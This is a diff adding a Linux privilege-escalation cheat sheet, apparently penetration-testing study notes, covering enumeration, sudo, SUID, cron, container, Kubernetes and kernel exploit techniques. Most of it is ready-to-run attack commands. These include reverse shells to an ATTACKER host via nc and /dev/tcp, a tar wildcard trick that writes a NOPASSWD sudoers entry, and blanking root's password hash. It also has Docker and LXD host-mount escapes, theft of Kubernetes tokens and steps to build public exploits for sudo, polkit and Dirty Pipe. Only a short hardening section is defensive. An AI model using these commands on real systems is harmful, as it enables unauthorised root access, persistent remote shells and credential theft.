@@ -1,0 +1,249 @@
+==================================================================
+LINUX PRIVILEGE ESCALATION -- CHEAT SHEET
+Enumeration | Misconfigurations | Containers | Kernel Exploits | Hardening
+==================================================================
+
+##################################################################
+# 1. ENUMERATION FUNDAMENTALS
+##################################################################
+whoami; id; hostname; ip a; sudo -l
+cat /etc/os-release                                        # OS / version
+uname -a                                                     # kernel version (check for public exploits)
+cat /etc/passwd ; cat /etc/group ; getent group sudo         # users/groups
+w ; who ; lastlog                                            # who's around
+ls /home                                                     # home dirs -> .bash_history, .ssh/, configs
+ls -la /etc/cron.daily/ ; cat /etc/crontab                   # cron jobs
+find / -path /proc -prune -o -type d -perm -o+w 2>/dev/null  # writable dirs
+find / -user root -perm -4000 -exec ls -ldb {} \; 2>/dev/null   # SUID binaries
+lsblk ; cat /etc/fstab ; df -h                               # mounted / unmounted filesystems
+ip a ; cat /etc/hosts ; arp -a ; route                       # network
+apt list --installed                                         # installed packages -> cross-check GTFOBins
+find / -type f \( -name *_hist -o -name *_history \) 2>/dev/null  # history files
+ps aux | grep root                                            # running processes; use pspy for live, root-free view
+
+# GTFOBins cross-check in one line:
+for i in $(curl -s https://gtfobins.org/api.json | jq -r '.executables | keys[]'); do
+  if grep -q "$i" installed_pkgs.list; then echo "Check for GTFO: $i"; fi
+done
+
+##################################################################
+# 2. CREDENTIAL HUNTING
+##################################################################
+grep 'DB_USER\|DB_PASSWORD' wp-config.php
+find / ! -path "*/proc/*" -iname "*config*" -type f 2>/dev/null
+ls ~/.ssh   # id_rsa, id_rsa.pub, known_hosts (check known_hosts for lateral movement targets)
+
+##################################################################
+# 3. PATH ABUSE
+##################################################################
+echo $PATH
+PATH=.:${PATH}; export PATH
+touch ls; echo 'echo "PATH ABUSE!!"' > ls; chmod +x ls
+ls          # runs your fake ls, not /bin/ls
+
+##################################################################
+# 4. WILDCARD ABUSE (tar --checkpoint-action)
+##################################################################
+# cron: */01 * * * * cd /home/user && tar -zcf backup.tar.gz *
+echo 'echo "user ALL=(root) NOPASSWD: ALL" >> /etc/sudoers' > root.sh
+echo "" > "--checkpoint-action=exec=sh root.sh"
+echo "" > --checkpoint=1
+# wait for cron -> sudo -l shows new NOPASSWD entry
+
+##################################################################
+# 5. ESCAPING RESTRICTED SHELLS
+##################################################################
+# command injection:    ls -l `pwd`
+# command substitution: $(cmd) or `cmd`
+# command chaining:     cmd1 ; cmd2   or   cmd1 | cmd2
+# env var abuse / shell functions depending on what the restricted shell allows
+
+##################################################################
+# 6. SPECIAL PERMISSIONS (SUID/SGID) + GTFOBINS
+##################################################################
+find / -user root -perm -4000 -exec ls -ldb {} \; 2>/dev/null   # SUID
+find / -user root -perm -6000 -exec ls -ldb {} \; 2>/dev/null   # SGID
+sudo apt-get update -o APT::Update::Pre-Invoke::=/bin/sh         # GTFOBins example
+
+##################################################################
+# 7. SUDO RIGHTS ABUSE
+##################################################################
+sudo -l
+# tcpdump postrotate-command example:
+echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ATTACKER 443 >/tmp/f' > /tmp/.test
+sudo /usr/sbin/tcpdump -ln -i ens192 -w /dev/null -W 1 -G 1 -z /tmp/.test -Z root
+
+##################################################################
+# 8. PRIVILEGED GROUPS
+##################################################################
+# lxd/lxc: import privileged container, mount host / at /mnt/root
+lxc image import alpine.tar.gz alpine.tar.gz.root --alias alpine
+lxc init alpine r00t -c security.privileged=true
+lxc config device add r00t mydev disk source=/ path=/mnt/root recursive=true
+lxc start r00t; lxc exec r00t /bin/sh
+
+# docker group: docker run -v /root:/mnt -it ubuntu
+# disk group:   debugfs on /dev/sdaX for raw filesystem access
+# adm group:    read all of /var/log
+
+##################################################################
+# 9. CAPABILITIES
+##################################################################
+find /usr/bin /usr/sbin /usr/local/bin /usr/local/sbin -type f -exec getcap {} \;
+# cap_dac_override on vim -> blank root's password hash:
+echo -e ':%s/^root:[^:]*:/root::/\nwq!' | /usr/bin/vim.basic -es /etc/passwd
+su   # no password prompt now
+
+##################################################################
+# 10. VULNERABLE SERVICES (example: Screen 4.5.0)
+##################################################################
+screen -v
+./screen_exploit.sh   # overwrites /etc/ld.so.preload via SUID screen
+
+##################################################################
+# 11. CRON JOB ABUSE
+##################################################################
+find / -path /proc -prune -o -type f -perm -o+w 2>/dev/null
+./pspy64 -pf -i 1000    # watch what cron actually runs
+echo 'bash -i >& /dev/tcp/ATTACKER/443 0>&1' >> /path/to/writable_root_script.sh
+
+##################################################################
+# 12. CONTAINERS (LXC/LXD)
+##################################################################
+lxc image import ubuntu-template.tar.xz --alias ubuntutemp
+lxc init ubuntutemp privesc -c security.privileged=true
+lxc config device add privesc host-root disk source=/ path=/mnt/root recursive=true
+lxc start privesc; lxc exec privesc /bin/bash
+
+##################################################################
+# 13. DOCKER
+##################################################################
+docker run -v /:/mnt --rm -it ubuntu chroot /mnt bash                              # in docker group
+docker -H unix:///var/run/docker.sock run -v /:/mnt --rm -it ubuntu chroot /mnt bash  # writable socket
+# from inside a container with a shared host dir: cat /hostsystem/root/.ssh/id_rsa
+
+##################################################################
+# 14. KUBERNETES
+##################################################################
+curl https://TARGET:10250/pods -k | jq .
+kubeletctl -i --server TARGET pods
+kubeletctl -i --server TARGET scan rce
+kubeletctl -i --server TARGET exec "id" -p POD -c CONTAINER
+kubeletctl -i --server TARGET exec "cat /var/run/secrets/kubernetes.io/serviceaccount/token" -p POD -c CONTAINER | tee k8.token
+kubectl --token=$(cat k8.token) --certificate-authority=ca.crt --server=https://TARGET:6443 auth can-i --list
+# if you can create pods: mount hostPath: {path: /} into a new pod, then read /root/.ssh/id_rsa
+
+##################################################################
+# 15. LOGROTATE (logrotten)
+##################################################################
+grep "create\|compress" /etc/logrotate.conf | grep -v "#"
+git clone https://github.com/whotwagner/logrotten.git && cd logrotten && gcc logrotten.c -o logrotten
+echo 'bash -i >& /dev/tcp/ATTACKER/9001 0>&1' > payload
+./logrotten -p ./payload /tmp/tmp.log
+
+##################################################################
+# 16. MISCELLANEOUS
+##################################################################
+# NFS no_root_squash:
+showmount -e TARGET ; cat /etc/exports
+gcc shell.c -o shell   # setuid(0); setgid(0); system("/bin/bash");
+sudo mount -t nfs TARGET:/tmp /mnt; cp shell /mnt; chmod u+s /mnt/shell
+# then on target: /tmp/shell -> instant root
+
+# tmux session hijack:
+ps aux | grep tmux ; ls -la /shareds ; tmux -S /shareds
+
+##################################################################
+# 17. KERNEL EXPLOITS
+##################################################################
+uname -a   # search "linux <version> exploit"
+gcc kernel_exploit.c -o kernel_exploit && ./kernel_exploit
+
+##################################################################
+# 18. SHARED LIBRARIES (LD_PRELOAD)
+##################################################################
+# requires env_keep+=LD_PRELOAD in sudoers
+gcc -fPIC -shared -o root.so root.c -nostartfiles   # _init() does setuid(0)+system("/bin/bash")
+sudo LD_PRELOAD=/tmp/root.so /usr/sbin/apache2 restart
+
+##################################################################
+# 19. SHARED OBJECT HIJACKING (RUNPATH)
+##################################################################
+ldd payroll ; readelf -d payroll | grep PATH   # RUNPATH points to a writable dir
+gcc src.c -fPIC -shared -o /writable/libshared.so   # implement the missing symbol
+./payroll   # root shell
+
+##################################################################
+# 20. PYTHON LIBRARY HIJACKING
+##################################################################
+# 1) module file itself is world-writable -> edit it directly
+# 2) a higher-priority sys.path dir is writable -> drop a same-named module there
+# 3) sudoers SETENV on python -> sudo PYTHONPATH=/tmp/ /usr/bin/python3 script.py
+
+##################################################################
+# 21. SUDO CVEs
+##################################################################
+sudo -V | head -n1
+git clone https://github.com/blasty/CVE-2021-3156.git && cd CVE-2021-3156 && make && ./sudo-hax-me-a-sandwich <target#>
+sudo -u#-1 <allowed-command>   # CVE-2019-14287, sudo <1.8.28
+
+##################################################################
+# 22. POLKIT (PWNKIT)
+##################################################################
+git clone https://github.com/arthepsy/CVE-2021-4034.git && cd CVE-2021-4034
+gcc cve-2021-4034-poc.c -o poc && ./poc
+
+##################################################################
+# 23. DIRTY PIPE (CVE-2022-0847, kernel 5.8-5.17)
+##################################################################
+git clone https://github.com/AlexisAhmed/CVE-2022-0847-DirtyPipe-Exploits.git
+cd CVE-2022-0847-DirtyPipe-Exploits && bash compile.sh
+./exploit-1                      # blanks root's password
+find / -perm -4000 2>/dev/null
+./exploit-2 /usr/bin/sudo        # or any discovered SUID binary
+
+##################################################################
+# 24. NETFILTER KERNEL BUGS
+##################################################################
+# CVE-2021-22555 (2.6-5.11), CVE-2022-25636 (5.4-5.6.10), CVE-2023-32233 (up to 6.3.1)
+uname -r
+wget https://raw.githubusercontent.com/google/security-research/master/pocs/linux/cve-2021-22555/exploit.c
+gcc -m32 -static exploit.c -o exploit && ./exploit
+
+##################################################################
+# 25. LINUX HARDENING
+##################################################################
+# unattended-upgrades / yum-cron for patching
+# audit writable files/dirs + SUID binaries; absolute paths in cron/sudoers
+# least-privilege sudo/groups; strong passphrase policy; SELinux/AppArmor
+# ./lynis audit system  for a hardening baseline
+
+==================================================================
+# DECISION GUIDE
+==================================================================
+
+sudo -l shows a NOPASSWD entry
+  -> Check if the binary is a known GTFOBin, or abuses a flag like tcpdump's -z
+
+A SUID/SGID binary is unusual (not in the standard list)
+  -> ldd it for custom shared libraries; readelf -d for a writable RUNPATH
+
+User is in lxd/docker/disk/adm group
+  -> Go straight to the matching container/device escape -- near-instant root
+
+A world-writable script or directory is touched by cron
+  -> Confirm with pspy, then append a reverse shell or swap the binary
+
+Kernel version looks old relative to release date
+  -> Search for a kernel exploit matching uname -a, but weigh stability risk
+
+A sudo-runnable Python/script-based command exists
+  -> Check for insecure write perms, PYTHONPATH, or LD_PRELOAD env_keep
+
+NFS export list shows no_root_squash
+  -> Mount remotely, drop a SUID shell owned by your local root
+
+Target is a container/pod (Docker, Kubernetes)
+  -> Check for a writable socket, shared host mount, or create-pod rights
+
+==================================================================
